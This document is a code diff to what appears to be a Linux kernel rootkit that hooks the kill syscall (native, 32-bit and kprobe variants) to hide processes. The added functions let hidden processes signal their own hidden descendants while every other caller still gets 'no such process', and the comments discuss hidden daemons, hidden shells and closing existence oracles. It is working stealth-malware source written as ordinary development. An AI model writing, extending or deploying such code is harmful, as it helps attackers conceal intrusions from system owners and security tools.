@@ -26,6 +26,40 @@ static inline bool should_hide_pid_by_int(int pid)
 
 /* For ptrace/sched_getattr/etc. an explicit probe of the current task must
  * keep working (a hidden daemon checking itself shouldn't get ESRCH). */
+static inline bool caller_is_hidden(void)
+{
+    if (!current)
+        return false;
+    return is_hidden_pid(current->pid) || is_hidden_pid(current->tgid) ||
+           is_child_pid(current->pid) || is_child_pid(current->tgid);
+}
+
+/* True only when @pid's real_parent chain reaches current. Restricting the
+ * kill exemption to real descendants keeps hidden shells able to signal
+ * their own hidden children without opening a hidden-to-hidden oracle. */
+static notrace bool pid_is_descendant_of_current(int pid)
+{
+    struct task_struct *p;
+    struct pid *pidp;
+    bool ret = false;
+    int depth = 0;
+
+    rcu_read_lock();
+    pidp = find_vpid(pid);
+    p = pidp ? pid_task(pidp, PIDTYPE_PID) : NULL;
+    while (p && depth++ < 64) {
+        if (p == current) {
+            ret = true;
+            break;
+        }
+        if (p->pid == 1)
+            break;
+        p = rcu_dereference(p->real_parent);
+    }
+    rcu_read_unlock();
+    return ret;
+}
+
 static inline bool should_hide_probe(int pid)
 {
     if (pid <= 0)
@@ -54,7 +88,8 @@ static notrace asmlinkage long hook_kill(const struct pt_regs *regs)
 
     /* Any signal number is the same existence oracle as kill(pid, 0):
      * Linux checks existence before validating sig. */
-    if (should_hide_probe(pid))
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     if (!orig_kill)
         return -ENOSYS;
@@ -333,7 +368,8 @@ static notrace asmlinkage long hook_kill_ia32(const struct pt_regs *regs)
 {
     int pid = (int)regs->bx;
 
-    if (should_hide_probe(pid))
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     if (!orig_kill_ia32)
         return -ENOSYS;
@@ -574,7 +610,8 @@ static notrace int hook_kill_kp(struct pt_regs *regs)
 {
     int pid = (int)regs->di;
 
-    if (should_hide_probe(pid))
+    if (should_hide_probe(pid) &&
+        !(caller_is_hidden() && pid_is_descendant_of_current(pid)))
         return -ESRCH;
     return 0;
 }
